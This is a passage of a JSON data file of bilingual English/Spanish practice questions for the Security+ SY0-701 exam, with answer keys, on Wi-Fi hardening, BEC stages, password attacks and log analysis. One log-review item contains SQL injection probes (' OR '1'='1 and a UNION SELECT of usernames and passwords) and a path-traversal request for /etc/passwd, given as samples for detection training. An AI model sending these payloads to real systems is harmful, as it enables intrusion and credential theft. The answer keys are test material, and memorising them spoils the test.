+        "hint": "Concéntrate en el control que aborda más directamente la restricción indicada.",
+        "explanation": "WPA3-Enterprise con 802.1X/EAP y AES-CCMP ofrece autenticación por usuario basada en certificados y cifrado robusto. WPS se deshabilita para eliminar una debilidad bien conocida, los invitados se aíslan en una VLAN separada y el filtrado MAC se deja deshabilitado porque las direcciones MAC pueden suplantarse y no aportan seguridad real adicional sobre 802.1X."
+      },
+      "tipo": "configuration",
+      "fields": [
+        {
+          "id": "f1",
+          "label": "Encryption protocol (WPA version)",
+          "options": [
+            {
+              "id": "f1o1",
+              "text": "WEP"
+            },
+            {
+              "id": "f1o2",
+              "text": "WPA"
+            },
+            {
+              "id": "f1o3",
+              "text": "WPA2-Personal"
+            },
+            {
+              "id": "f1o4",
+              "text": "WPA3-Enterprise"
+            }
+          ],
+          "correctOptionId": "f1o4"
+        },
+        {
+          "id": "f2",
+          "label": "Authentication method",
+          "options": [
+            {
+              "id": "f2o1",
+              "text": "Open (no auth)"
+            },
+            {
+              "id": "f2o2",
+              "text": "Pre-shared key (PSK)"
+            },
+            {
+              "id": "f2o3",
+              "text": "WPS PIN"
+            },
+            {
+              "id": "f2o4",
+              "text": "802.1X/EAP"
+            }
+          ],
+          "correctOptionId": "f2o4"
+        },
+        {
+          "id": "f3",
+          "label": "Data cipher",
+          "options": [
+            {
+              "id": "f3o1",
+              "text": "TKIP"
+            },
+            {
+              "id": "f3o2",
+              "text": "RC4"
+            },
+            {
+              "id": "f3o3",
+              "text": "AES-CCMP"
+            },
+            {
+              "id": "f3o4",
+              "text": "NULL (no encryption)"
+            }
+          ],
+          "correctOptionId": "f3o3"
+        },
+        {
+          "id": "f4",
+          "label": "Wi-Fi Protected Setup (WPS)",
+          "options": [
+            {
+              "id": "f4o1",
+              "text": "Enabled (PIN)"
+            },
+            {
+              "id": "f4o2",
+              "text": "Enabled (push-button)"
+            },
+            {
+              "id": "f4o3",
+              "text": "Disabled"
+            },
+            {
+              "id": "f4o4",
+              "text": "Required"
+            }
+          ],
+          "correctOptionId": "f4o3"
+        },
+        {
+          "id": "f5",
+          "label": "Guest network",
+          "options": [
+            {
+              "id": "f5o1",
+              "text": "Disabled"
+            },
+            {
+              "id": "f5o2",
+              "text": "Separate VLAN with no corporate access"
+            },
+            {
+              "id": "f5o3",
+              "text": "Same subnet as corporate"
+            },
+            {
+              "id": "f5o4",
+              "text": "Bridged to corporate"
+            }
+          ],
+          "correctOptionId": "f5o2"
+        },
+        {
+          "id": "f6",
+          "label": "MAC address filtering",
+          "options": [
+            {
+              "id": "f6o1",
+              "text": "Disabled (rely on 802.1X/EAP instead)"
+            },
+            {
+              "id": "f6o2",
+              "text": "Allowlist (whitelist)"
+            },
+            {
+              "id": "f6o3",
+              "text": "Denylist (blacklist)"
+            },
+            {
+              "id": "f6o4",
+              "text": "Randomized"
+            }
+          ],
+          "correctOptionId": "f6o1"
+        }
+      ]
+    },
+    {
+      "id": "pbq-d2-011",
+      "sourceId": "pbq-2-011",
+      "dominio": "dominio-2",
+      "objetivo": "2.2",
+      "origen": "bank-105",
+      "origenLabel": "Banco PBQ SY0-701",
+      "en": {
+        "title": "Sequence Ordering (2.2)",
+        "prompt": "Arrange the steps of a typical business email compromise (BEC) attack in the correct order, from reconnaissance to recovery.",
+        "context": "A finance team was tricked into wiring funds. Reconstruct the adversary's progression to improve detection.",
+        "hint": "Think about what the attacker must learn and do before any money actually moves.",
+        "explanation": "BEC starts with reconnaissance, then account spoofing or compromise, a fraudulent instruction, the victim's payment, laundering through mules, and finally detection and recovery. Understanding the chain helps spot it earlier."
+      },
+      "es": {
+        "title": "Ordenamiento de secuencia (2.2)",
+        "prompt": "Ordena los pasos de un ataque típico de compromiso del correo electrónico empresarial (BEC) en la secuencia correcta, desde el reconocimiento hasta la recuperación.",
+        "context": "Un equipo de finanzas fue engañado para realizar una transferencia bancaria. Reconstruye la progresión del adversario para mejorar la detección.",
+        "hint": "Piensa en lo que el atacante debe investigar y hacer antes de que se mueva el dinero.",
+        "explanation": "El BEC comienza con el reconocimiento, seguido de la suplantación o compromiso de la cuenta, una instrucción fraudulenta, el pago de la víctima, el blanqueo mediante mulas financieras y, finalmente, la detección y recuperación. Comprender la cadena ayuda a detectarlo antes."
+      },
+      "tipo": "ordering",
+      "items": [
+        {
+          "id": "i1",
+          "text": "Reconnaissance of executives and vendor relationships"
+        },
+        {
+          "id": "i2",
+          "text": "Spoof or compromise a trusted email account"
+        },
+        {
+          "id": "i3",
+          "text": "Send a fraudulent wire or payment instruction"
+        },
+        {
+          "id": "i4",
+          "text": "Finance initiates the payment to the attacker account"
+        },
+        {
+          "id": "i5",
+          "text": "Funds are moved through money-mule accounts"
+        },
+        {
+          "id": "i6",
+          "text": "Detection, containment, and recovery"
+        }
+      ],
+      "correctOrder": [
+        "i1",
+        "i2",
+        "i3",
+        "i4",
+        "i5",
+        "i6"
+      ]
+    },
+    {
+      "id": "pbq-d2-012",
+      "sourceId": "pbq-2-012",
+      "dominio": "dominio-2",
+      "objetivo": "2.4",
+      "origen": "bank-105",
+      "origenLabel": "Banco PBQ SY0-701",
+      "en": {
+        "title": "Word Bank (2.4)",
+        "prompt": "Select the term that best completes each description of a common attack or vulnerability. Use each word from the bank exactly once.\n1. An attacker relays and alters communication between two parties who believe they are talking directly - a ____ attack.\n2. Repeated login attempts with many passwords until one works is a ____ attack.\n3. Sending forged requests from a trusted user's browser without their knowledge is ____.\n4. Overflowing a buffer to execute arbitrary code is a ____.",
+        "context": "Network and application attacks exploit specific weaknesses; naming them correctly drives the right mitigation.",
+        "hint": "Apply the principle that most directly satisfies the requirement described.",
+        "explanation": "Man-in-the-middle intercepts sessions, brute-force guesses credentials, cross-site request forgery (CSRF) issues forged browser requests, and buffer overflow overwrites memory to run attacker code."
+      },
+      "es": {
+        "title": "Banco de palabras (2.4)",
+        "prompt": "Selecciona el término que mejor completa cada descripción de un ataque o vulnerabilidad común. Usa cada palabra del banco exactamente una vez.\n1. Un atacante intercepta y altera la comunicación entre dos partes que creen estar hablando directamente: un ataque ____.\n2. Intentos repetidos de inicio de sesión con muchas contraseñas hasta que una funciona es un ataque de ____.\n3. Enviar solicitudes falsificadas desde el navegador de un usuario de confianza sin su conocimiento es ____.\n4. Desbordar un búfer para ejecutar código arbitrario es un ____.",
+        "context": "Los ataques de red y aplicaciones explotan debilidades específicas; nombrarlos correctamente orienta la mitigación adecuada.",
+        "hint": "Aplica el principio que satisface más directamente el requisito descrito.",
+        "explanation": "Man-in-the-middle (MitM / On-path) intercepta sesiones, brute-force adivina credenciales, cross-site request forgery (CSRF) emite solicitudes falsificadas desde el navegador y Buffer Overflow sobrescribe memoria para ejecutar código del atacante."
+      },
+      "tipo": "word-bank",
+      "bank": [
+        {
+          "id": "w1",
+          "text": "man-in-the-middle"
+        },
+        {
+          "id": "w2",
+          "text": "brute-force"
+        },
+        {
+          "id": "w3",
+          "text": "cross-site request forgery"
+        },
+        {
+          "id": "w4",
+          "text": "buffer overflow"
+        },
+        {
+          "id": "w5",
+          "text": "privilege escalation"
+        },
+        {
+          "id": "w6",
+          "text": "SQL injection"
+        }
+      ],
+      "blanks": [
+        {
+          "id": "b1",
+          "label": "Relay and alter communication",
+          "correctOptionId": "w1"
+        },
+        {
+          "id": "b2",
+          "label": "Many password guesses",
+          "correctOptionId": "w2"
+        },
+        {
+          "id": "b3",
+          "label": "Forged browser requests",
+          "correctOptionId": "w3"
+        },
+        {
+          "id": "b4",
+          "label": "Buffer overrun to run code",
+          "correctOptionId": "w4"
+        }
+      ]
+    },
+    {
+      "id": "pbq-d2-013",
+      "sourceId": "pbq-2-013",
+      "dominio": "dominio-2",
+      "objetivo": "2.3",
+      "origen": "bank-105",
+      "origenLabel": "Banco PBQ SY0-701",
+      "en": {
+        "title": "Connect each vulnerability to the BEST defense",
+        "prompt": "Connect each vulnerability to the BEST defense. Each defense is used once.",
+        "context": "The risk register lists common weaknesses. Match each to the control that most directly reduces it.",
+        "hint": "Pick the control that directly removes or blocks the stated weakness.",
+        "explanation": "Patch or WAF-virtual-patch the CVE, encrypt credentials with TLS, require MFA on VPN, lock the bucket with a least-privilege policy, and use parameterized queries to stop SQLi. Awareness training helps but is not the direct technical control for these specific weaknesses."
+      },
+      "es": {
+        "title": "Conecta cada vulnerabilidad con la MEJOR defensa",
+        "prompt": "Conecta cada vulnerabilidad con la MEJOR defensa. Cada defensa se utiliza una sola vez.",
+        "context": "El registro de riesgos enumera debilidades comunes. Relaciona cada una con el control que la reduce de forma más directa.",
+        "hint": "Elige el control que elimina o bloquea directamente la debilidad indicada.",
+        "explanation": "Aplica parches o parcheo virtual con WAF para el CVE, cifra las credenciales con TLS, exige MFA en la VPN, restringe el bucket con una política de mínimo privilegio y utiliza consultas parametrizadas para detener SQLi. La formación de concienciación ayuda, pero no es el control técnico directo para estas debilidades específicas."
+      },
+      "tipo": "matching",
+      "options": [
+        {
+          "id": "t1",
+          "text": "Patch management / virtual patching"
+        },
+        {
+          "id": "t2",
+          "text": "Encryption in transit (TLS)"
+        },
+        {
+          "id": "t3",
+          "text": "Enforce multi-factor authentication"
+        },
+        {
+          "id": "t4",
+          "text": "Least-privilege bucket policy and block public access"
+        },
+        {
+          "id": "t5",
+          "text": "Parameterized queries / input validation"
+        },
+        {
+          "id": "t6",
+          "text": "Security awareness training"
+        }
+      ],
+      "rows": [
+        {
+          "id": "p1",
+          "label": "Unpatched known CVE on a public server",
+          "correctOptionId": "t1"
+        },
+        {
+          "id": "p2",
+          "label": "Plaintext credentials sent across the network",
+          "correctOptionId": "t2"
+        },
+        {
+          "id": "p3",
+          "label": "No second factor on the VPN login",
+          "correctOptionId": "t3"
+        },
+        {
+          "id": "p4",
+          "label": "A cloud storage bucket open to the public",
+          "correctOptionId": "t4"
+        },
+        {
+          "id": "p5",
+          "label": "SQL injection in a login form",
+          "correctOptionId": "t5"
+        }
+      ]
+    },
+    {
+      "id": "pbq-d2-014",
+      "sourceId": "pbq-2-014",
+      "dominio": "dominio-2",
+      "objetivo": "2.4",
+      "origen": "bank-105",
+      "origenLabel": "Banco PBQ SY0-701",
+      "en": {
+        "title": "Match each password attack to its description",
+        "prompt": "Match each password attack to its description. Each attack is used once.",
+        "context": "The identity team is tuning account-protection controls and needs to recognize attack methods.",
+        "hint": "Match each method to how it guesses or captures the secret.",
+        "explanation": "Dictionary attacks use wordlists, brute force exhausts the keyspace, credential stuffing replays breached pairs, rainbow tables reverse hashed passwords with precomputation, and keyloggers capture input directly. Phishing steals credentials by deception, not by cracking."
+      },
+      "es": {
+        "title": "Relaciona cada ataque a contraseñas con su descripción",
+        "prompt": "Relaciona cada ataque a contraseñas con su descripción. Cada ataque se utiliza una sola vez.",
+        "context": "El equipo de identidad está ajustando los controles de protección de cuentas y necesita reconocer los métodos de ataque.",
+        "hint": "Relaciona cada método con la forma en que adivina o captura el secreto.",
+        "explanation": "Los ataques de diccionario usan listas de palabras, la fuerza bruta agota el espacio de claves, el Credential Stuffing reutiliza pares filtrados en brechas, la Rainbow Table revierte hashes mediante tablas precomputadas y los keyloggers capturan directamente las pulsaciones de teclas. El Phishing roba credenciales mediante engaño, no mediante descifrado."
+      },
+      "tipo": "matching",
+      "options": [
+        {
+          "id": "t1",
+          "text": "Dictionary attack"
+        },
+        {
+          "id": "t2",
+          "text": "Brute-force attack"
+        },
+        {
+          "id": "t3",
+          "text": "Credential stuffing"
+        },
+        {
+          "id": "t4",
+          "text": "Rainbow table"
+        },
+        {
+          "id": "t5",
+          "text": "Keylogger"
+        },
+        {
+          "id": "t6",
+          "text": "Phishing"
+        }
+      ],
+      "rows": [
+        {
+          "id": "p1",
+          "label": "Tries every word in a common dictionary list",
+          "correctOptionId": "t1"
+        },
+        {
+          "id": "p2",
+          "label": "Tries every possible character combination until correct",
+          "correctOptionId": "t2"
+        },
+        {
+          "id": "p3",
+          "label": "Reuses leaked credentials from other breaches",
+          "correctOptionId": "t3"
+        },
+        {
+          "id": "p4",
+          "label": "Looks up hashes in a table of precomputed passwords",
+          "correctOptionId": "t4"
+        },
+        {
+          "id": "p5",
+          "label": "Captures keystrokes with a hardware or software implant",
+          "correctOptionId": "t5"
+        }
+      ]
+    },
+    {
+      "id": "pbq-d2-015",
+      "sourceId": "pbq-2-015",
+      "dominio": "dominio-2",
+      "objetivo": "2.4",
+      "origen": "bank-105",
+      "origenLabel": "Banco PBQ SY0-701",
+      "en": {
+        "title": "Review the SSH authentication log below",
+        "prompt": "Review the SSH authentication log below. Select the THREE lines that together indicate a brute-force password attack against the root account from a single source.",
+        "context": "Brute force appears as many rapid failed logins for one account from one IP, sometimes followed by a success.",
+        "hint": "Look for repeated failures for the same account from the same address in a short window.",
+        "explanation": "Lines l1, l2, and l3 show three rapid 'Failed password for root' attempts from the same source IP (203.0.113.7) within seconds - the signature of a brute-force attempt. The other lines are normal activity or a single unrelated failure."
+      },
+      "es": {
+        "title": "Revisa el siguiente registro de autenticación SSH",
+        "prompt": "Revisa el siguiente registro de autenticación SSH. Selecciona las TRES líneas que en conjunto indican un ataque de contraseña por fuerza bruta contra la cuenta root desde un único origen.",
+        "context": "La fuerza bruta aparece como múltiples inicios de sesión fallidos rápidos para una cuenta desde una misma IP, a veces seguidos de un éxito.",
+        "hint": "Busca fallos repetidos para la misma cuenta desde la misma dirección en una ventana corta de tiempo.",
+        "explanation": "Las líneas l1, l2 y l3 muestran tres intentos rápidos de 'Failed password for root' desde la misma IP de origen (203.0.113.7) en cuestión de segundos: la firma clásica de un intento de fuerza bruta. Las otras líneas corresponden a actividad normal o a un fallo único no relacionado."
+      },
+      "tipo": "evidence",
+      "artifact": {
+        "label": "/var/log/secure (SSH auth)",
+        "format": "log",
+        "lines": [
+          {
+            "id": "l1",
+            "text": "Jan 10 08:12:01 sshd[101]: Failed password for root from 203.0.113.7 port 41222 ssh2"
+          },
+          {
+            "id": "l2",
+            "text": "Jan 10 08:12:03 sshd[102]: Failed password for root from 203.0.113.7 port 41223 ssh2"
+          },
+          {
+            "id": "l3",
+            "text": "Jan 10 08:12:05 sshd[103]: Failed password for root from 203.0.113.7 port 41224 ssh2"
+          },
+          {
+            "id": "l4",
+            "text": "Jan 10 09:01:12 sshd[400]: Accepted password for alice from 10.0.0.15 port 51000 ssh2"
+          },
+          {
+            "id": "l5",
+            "text": "Jan 10 08:15:40 httpd[200]: GET /index.html 200 10.0.0.20"
+          },
+          {
+            "id": "l6",
+            "text": "Jan 10 08:18:22 sshd[105]: Failed password for admin from 198.51.100.4 port 33110 ssh2"
+          },
+          {
+            "id": "l7",
+            "text": "Jan 10 08:25:01 kernel: eth0: link up, 1000 Mbps full duplex"
+          }
+        ]
+      },
+      "selectCount": 3,
+      "correctLineIds": [
+        "l1",
+        "l2",
+        "l3"
+      ]
+    },
+    {
+      "id": "pbq-d2-016",
+      "sourceId": "pbq-2-016",
+      "dominio": "dominio-2",
+      "objetivo": "2.4",
+      "origen": "bank-105",
+      "origenLabel": "Banco PBQ SY0-701",
+      "en": {
+        "title": "Review the Apache access log from a public web application server",
+        "prompt": "Review the Apache access log from a public web application server. Select the TWO lines that BEST indicate SQL injection attempts against the application.",
+        "context": "SQL injection shows up in web logs as unexpected characters in query strings: URL-encoded quotes (%27), OR conditions, and UNION SELECT clauses. A directory-traversal request is a different attack class.",
+        "hint": "Injection attempts appear in the query string as encoded quote characters and logic operators, or as clauses that pull extra columns — the signature lives in the URL parameters, not in the request path or response code.",
+        "explanation": "Line l2 injects a URL-encoded OR condition (%27 = apostrophe, %20 = space, %3D = equals) that evaluates to true for every row — the classic ' OR '1'='1 probe that bypasses authentication or dumps all records. Line l3 uses UNION SELECT to exfiltrate the username and password columns from the users table — the definitive SQLi signature. The other lines are normal requests or a directory-traversal probe (l7), which is a different attack class and not SQL injection."
+      },
+      "es": {
+        "title": "Revisa el registro de acceso de Apache de un servidor de aplicaciones web público",
+        "prompt": "Revisa el registro de acceso de Apache de un servidor de aplicaciones web público. Selecciona las DOS líneas que MEJOR indican intentos de SQLi contra la aplicación.",
+        "context": "La inyección SQL (SQLi) aparece en los registros web como caracteres inesperados en las cadenas de consulta: comillas codificadas en URL (%27), condiciones OR y cláusulas UNION SELECT. Una solicitud de Path Traversal corresponde a otra clase de ataque.",
+        "hint": "Los intentos de inyección aparecen en la cadena de consulta como comillas codificadas y operadores lógicos, o como cláusulas que extraen columnas adicionales; la firma está en los parámetros de la URL, no en la ruta ni en el código de respuesta.",
+        "explanation": "La línea l2 inyecta una condición OR codificada en URL (%27 = apóstrofe, %20 = espacio, %3D = igual) que se evalúa como verdadera para cada fila: la prueba clásica ' OR '1'='1 que omite la autenticación o vuelca todos los registros. La línea l3 utiliza UNION SELECT para exfiltrar las columnas username y password de la tabla users: la firma definitiva de SQLi. Las demás líneas son solicitudes normales o un sondeo de Path Traversal (l7), que es otra clase de ataque y no SQLi."
+      },
+      "tipo": "evidence",
+      "artifact": {
+        "label": "/var/log/apache2/access.log — web-01",
+        "format": "log",
+        "lines": [
+          {
+            "id": "l1",
+            "text": "GET /products?id=101 HTTP/1.1\" 200 (2.1 KB)"
+          },
+          {
+            "id": "l2",
+            "text": "GET /products?id=101%27%20OR%20%271%27%3D%271 HTTP/1.1\" 200 (4.8 KB)"
+          },
+          {
+            "id": "l3",
+            "text": "GET /products?id=101%20UNION%20SELECT%20username,password%20FROM%20users HTTP/1.1\" 200 (9.3 KB)"
+          },
+          {
+            "id": "l4",
+            "text": "GET /login HTTP/1.1\" 302 Found (0.9 KB)"
+          },
+          {
+            "id": "l5",
+            "text": "GET /images/logo.png HTTP/1.1\" 200 (1.1 KB)"
+          },
+          {
+            "id": "l6",
+            "text": "POST /search HTTP/1.1\" 200 (0.4 KB)"
+          },
+          {
+            "id": "l7",
+            "text": "GET /../../../../etc/passwd HTTP/1.1\" 404 (0.3 KB)"
+          },
+          {
+            "id": "l8",
+            "text": "GET /admin HTTP/1.1\" 403 Forbidden (0.2 KB)"
+          }
+        ]
+      },
+      "selectCount": 2,
+      "correctLineIds": [
+        "l2",
+        "l3"
+      ]
+    },
+    {
+      "id": "pbq-d2-017",
+      "sourceId": "pbq-2-017",
+      "dominio": "dominio-2",
+      "objetivo": "2.4",
+      "origen": "bank-105",
+      "origenLabel": "Banco PBQ SY0-701",
+      "en": {
+        "title": "Review the Windows Security event log from domain controller DC01",
+        "prompt": "Review the Windows Security event log from domain controller DC01. Select the line that BEST indicates a successful brute-force attack against an administrative account.",
+        "context": "A successful brute force appears as a burst of failed logons (Event ID 4625) from one source followed by a successful logon (Event ID 4624) from the SAME source.",
+        "hint": "A successful intrusion stands out as a success that immediately follows a burst of failures for the same account from the same source — one event ties the pattern together.",
+        "explanation": "Lines l2–l4 show repeated failed logons for the administrator account from the external IP 203.0.113.5, and line l5 shows a successful logon for that SAME account from the SAME IP moments later — the attacker guessed the password. The success line is the proof the brute force succeeded and the account is compromised. l1 and l7 are a normal user's activity, and l6 is a lockout of a different account (a side effect, not the compromise itself)."
+      },
+      "es": {
+        "title": "Revisa el registro de eventos de Windows Security del controlador de dominio DC01",
+        "prompt": "Revisa el registro de eventos de Windows Security del controlador de dominio DC01. Selecciona la línea que MEJOR indica un ataque exitoso de fuerza bruta contra una cuenta administrativa.",
+        "context": "Un ataque exitoso de fuerza bruta aparece como una ráfaga de inicios de sesión fallidos (Event ID 4625) desde un origen seguida de un inicio de sesión exitoso (Event ID 4624) desde el MISMO origen.",
+        "hint": "Una intrusión exitosa destaca como un éxito que sigue inmediatamente a una ráfaga de fallos para la misma cuenta y desde el mismo origen: un único evento conecta todo el patrón.",
+        "explanation": "Las líneas l2–l4 muestran repetidos inicios de sesión fallidos para la cuenta administrator desde la IP externa 203.0.113.5, y la línea l5 muestra un inicio de sesión exitoso para esa MISMA cuenta desde la MISMA IP instantes después: el atacante adivinó la contraseña. La línea de éxito es la prueba de que la fuerza bruta tuvo éxito y la cuenta está comprometida. l1 y l7 son actividad de un usuario normal, y l6 es el bloqueo de una cuenta distinta (un efecto secundario, no el compromiso en sí)."
+      },
+      "tipo": "evidence",
+      "artifact": {
+        "label": "Security event log — DC01",
+        "format": "log",
+        "lines": [
+          {
+            "id": "l1",
+            "text": "Event 4624 — Successful logon. Account: jsmith. Source IP: 10.0.0.50"
+          },
+          {
+            "id": "l2",
+            "text": "Event 4625 — Failed logon. Account: administrator. Source IP: 203.0.113.5"
+          },
+          {
+            "id": "l3",
+            "text": "Event 4625 — Failed logon. Account: administrator. Source IP: 203.0.113.5"
+          },
+          {
+            "id": "l4",
+            "text": "Event 4625 — Failed logon. Account: administrator. Source IP: 203.0.113.5"
+          },
+          {
+            "id": "l5",
+            "text": "Event 4624 — Successful logon. Account: administrator. Source IP: 203.0.113.5"
+          },
+          {
+            "id": "l6",
+            "text": "Event 4740 — Account locked out. Account: svc_backup. Source: DC02"
+          },
+          {
+            "id": "l7",
+            "text": "Event 4634 — Logoff. Account: jsmith. Source IP: 10.0.0.50"
+          }
+        ]
+      },
+      "selectCount": 1,
+      "correctLineIds": [
+        "l5"
+      ]
+    },
+    {
+      "id": "pbq-d2-018",
+      "sourceId": "pbq-2-801",
+      "dominio": "dominio-2",
+      "objetivo": "2.4",
+      "origen": "bank-105",
+      "origenLabel": "Banco PBQ SY0-701",
+      "en": {
+        "title": "Category Classification (2.4)",
+        "prompt": "An analyst is categorizing recent incidents by the primary technique the attacker used to gain access. Drag each item into the category that BEST fits; one category will remain empty.",
+        "context": "Some attacks abuse credentials or sessions, some abuse input handling in code, and some manipulate people. Physical attacks are a separate category not represented here.",
+        "hint": "Categorize by the mechanism the attacker relies on: abusing credentials or sessions, injecting into code, or deceiving a person. One bucket is not represented by any of these items.",
+        "explanation": "Password spray and session hijacking abuse credentials or sessions (b1). SQL injection abuses input handling in application code (b2). Smishing and spear phishing manipulate people through social engineering (b3). None of these are physical attacks, so that bucket stays empty."
+      },
+      "es": {
+        "title": "Clasificación por categorías (2.4)",
+        "prompt": "Un analista está clasificando incidentes recientes según la técnica principal que utilizó el atacante para obtener acceso. Arrastra cada elemento a la categoría que MEJOR se ajuste; una categoría quedará vacía.",
+        "context": "Algunos ataques abusan de credenciales o sesiones, otros abusan del manejo de entradas en el código y otros manipulan a personas. Los ataques físicos son una categoría separada que no está representada aquí.",
+        "hint": "Clasifica según el mecanismo en el que se apoya el atacante: abusar de credenciales o sesiones, inyectar en código o engañar a una persona. Uno de los contenedores no tiene ningún elemento asignado.",
+        "explanation": "Password spray y secuestro de sesión (session hijacking) abusan de credenciales o sesiones (b1). SQLi abusa del manejo de entradas en el código de la aplicación (b2). Smishing y Spear Phishing manipulan a las personas mediante ingeniería social (b3). Ninguno de estos es un ataque físico, por lo que ese contenedor queda vacío."
+      },
+      "tipo": "sort",
+      "buckets": [
+        {
+          "id": "b1",
+          "label": "Credential & session theft"
+        },
+        {
+          "id": "b2",
+          "label": "Injection & code"
+        },
+        {
+          "id": "b3",
+          "label": "Social engineering"
+        },
+        {
+          "id": "b4",
+          "label": "Physical attacks"
+        }
+      ],
+      "items": [
+        {
+          "id": "i1",
+          "text": "Password spray",
+          "correctBucketId": "b1"
+        },
+        {
+          "id": "i2",
+          "text": "SQL injection",
+          "correctBucketId": "b2"
+        },
+        {
+          "id": "i3",
+          "text": "Smishing",
+          "correctBucketId": "b3"
+        },
+        {
+          "id": "i4",
+          "text": "Session hijacking",
+          "correctBucketId": "b1"
+        },
+        {
+          "id": "i5",
+          "text": "Spear phishing",
+          "correctBucketId": "b3"
+        }
+      ]
+    },
+    {
+      "id": "pbq-d2-019",
+      "sourceId": "pbq-2-802",
+      "dominio": "dominio-2",
+      "objetivo": "2.4",
+      "origen": "bank-105",
+      "origenLabel": "Banco PBQ SY0-701",
+      "en": {
+        "title": "Match each attack to its best description",
+        "prompt": "Match each attack to its best description. Each description is used once.",
+        "context": "New analysts are building a mental map of common attack outcomes.",
+        "hint": "Pair each attack with the result it produces rather than the tool it uses.",
+        "explanation": "DoS exhausts availability, MitM inserts itself in the channel, ransomware encrypts for extortion, phishing lures credentials, and social engineering manipulates trust. A logic bomb is dormant malicious code, not described here."
+      },
+      "es": {
+        "title": "Relaciona cada ataque con su mejor descripción",
+        "prompt": "Relaciona cada ataque con su mejor descripción. Cada descripción se utiliza una sola vez.",
+        "context": "Los analistas nuevos están construyendo un mapa mental de los resultados habituales de los ataques.",
+        "hint": "Empareja cada ataque con el resultado que produce en lugar de la herramienta que utiliza.",
+        "explanation": "DoS agota la disponibilidad, MitM se interpone en el canal, Ransomware cifra para extorsionar, Phishing atrae para robar credenciales y la ingeniería social manipula la confianza. Una bomba lógica es código malicioso latente, no descrito aquí."
+      },
+      "tipo": "matching",
+      "options": [
+        {
+          "id": "t1",
+          "text": "Denial of service (DoS)"
+        },
+        {
+          "id": "t2",
+          "text": "Man-in-the-middle (MitM)"
+        },
+        {
+          "id": "t3",
+          "text": "Ransomware"
+        },
+        {
+          "id": "t4",
+          "text": "Phishing"
+        },
+        {
+          "id": "t5",
+          "text": "Social engineering"
+        },
+        {
+          "id": "t6",
+          "text": "Logic bomb"
+        }
+      ],
+      "rows": [
+        {
+          "id": "p1",
+          "label": "Overwhelms a server with traffic so it cannot respond",
+          "correctOptionId": "t1"
+        },
+        {
+          "id": "p2",
+          "label": "Secretly intercepts and alters communication between two parties",
+          "correctOptionId": "t2"
+        },
+        {
+          "id": "p3",
+          "label": "Encrypts a victim's files and demands payment for the key",
+          "correctOptionId": "t3"
+        },
+        {
+          "id": "p4",
+          "label": "Tricks a user into revealing credentials or data",
+          "correctOptionId": "t4"
+        },
+        {
+          "id": "p5",
+          "label": "Exploits human trust to gather information",
+          "correctOptionId": "t5"
+        }
+      ]
+    },
+    {
+      "id": "pbq-d2-020",
+      "sourceId": "pbq-2-018",
+      "dominio": "dominio-2",
+      "objetivo": "2.2",
+      "origen": "bank-105",
+      "origenLabel": "Banco PBQ SY0-701",
+      "en": {
+        "title": "Word Bank (2.2)",
+        "prompt": "An incident responder is cataloging how recent attacks reached the organization. Complete each statement by placing the correct threat-vector category in the blank. Click a word chip, then click the blank to assign it. Each word is used once; three extra words are distractors.\n\n1. A bulk email campaign that delivers a malicious link reaches users through a ____ vector.\n\n2. An employee connects a company laptop to an open, unencrypted hotel Wi-Fi network, exposing traffic through an unsecure ____ vector.\n\n3. An attacker compromises a managed service provider's remote-access tool and uses it to push malware into the provider's client networks — a ____ vector.\n\n4. An attacker impersonates a senior executive to pressure a finance employee into approving a fraudulent wire transfer — a ____ vector.",
+        "context": "Click a word chip, then click the blank to assign it. Each word is used once; extra words are distractors.",
+        "hint": "Match each statement to the broad category of pathway the attack used. Several statements describe related tactics, so focus on the defining characteristic of each scenario.",
+        "explanation": "Message-based vectors travel through email, SMS, or instant messaging. Network-based vectors exploit unsecured wired or wireless connections. Supply-chain vectors compromise a trusted provider, vendor, or supplier such as an MSP. Social-engineering vectors manipulate people through impersonation. File-based, voice call, and zero-day are plausible terms but do not match these four scenarios."
+      },
+      "es": {
+        "title": "Banco de palabras (2.2)",
+        "prompt": "Un respondedor de incidentes está catalogando cómo llegaron los ataques recientes a la organización. Completa cada enunciado colocando la categoría correcta de vector de amenaza en el espacio en blanco. Haz clic en una ficha de palabra y luego en el espacio en blanco para asignarla. Cada palabra se usa una vez; tres palabras adicionales son distractores.\n\n1. Una campaña de correo masivo que entrega un enlace malicioso alcanza a los usuarios mediante un vector ____.\n\n2. Un empleado conecta un portátil corporativo a una red Wi-Fi de hotel abierta y sin cifrar, exponiendo el tráfico mediante un vector ____ inseguro.\n\n3. Un atacante compromete la herramienta de acceso remoto de un proveedor de servicios gestionados (MSP) y la usa para distribuir malware a las redes de sus clientes: un vector ____.\n\n4. Un atacante suplanta a un alto ejecutivo para presionar a un empleado de finanzas a aprobar una transferencia fraudulenta: un vector ____.",
+        "context": "Haz clic en una ficha de palabra y luego en el espacio en blanco para asignarla. Cada palabra se usa una vez; las palabras sobrantes son distractores.",
+        "hint": "Relaciona cada enunciado con la categoría general de vía que utilizó el ataque. Varios enunciados describen tácticas relacionadas, así que céntrate en la característica definitoria de cada escenario.",
+        "explanation": "Los vectores basados en mensajes (Message-based) viajan por correo electrónico, SMS o mensajería instantánea. Los vectores basados en red (Network-based) explotan conexiones cableadas o inalámbricas no seguras. Los vectores de cadena de suministro (Supply chain) comprometen a un proveedor o suministrador de confianza, como un MSP. Los vectores de ingeniería social (Social engineering) manipulan a las personas mediante suplantación. File-based, Voice call y Zero-day son términos plausibles, pero no corresponden a estos cuatro escenarios."
+      },
+      "tipo": "word-bank",
+      "bank": [
+        {
+          "id": "w1",
+          "text": "Message-based"
+        },
+        {
+          "id": "w2",
+          "text": "Network-based"
+        },
+        {
+          "id": "w3",
+          "text": "Supply chain"
+        },
+        {
+          "id": "w4",
+          "text": "Social engineering"
+        },
+        {
+          "id": "w5",
+          "text": "File-based"
+        },
+        {
+          "id": "w6",
+          "text": "Voice call"
+        },
+        {
+          "id": "w7",
+          "text": "Zero-day"
+        }
+      ],
+      "blanks": [
+        {
+          "id": "b1",
+          "label": "1. Delivery channel for a malicious-link email",
+          "correctOptionId": "w1"
+        },
+        {
+          "id": "b2",
+          "label": "2. Unsecured wireless connection",
+          "correctOptionId": "w2"
+        },
+        {
+          "id": "b3",
+          "label": "3. Compromised service-provider tool",
+          "correctOptionId": "w3"
+        },
+        {
+          "id": "b4",
+          "label": "4. Executive impersonation fraud",
+          "correctOptionId": "w4"
+        }
+      ]
+    },
+    {
+      "id": "pbq-d2-021",
+      "sourceId": "pbq-2-019",
+      "dominio": "dominio-2",
+      "objetivo": "2.5",
+      "origen": "bank-105",
+      "origenLabel": "Banco PBQ SY0-701",
+      "en": {
+        "title": "Word Bank (2.5)",
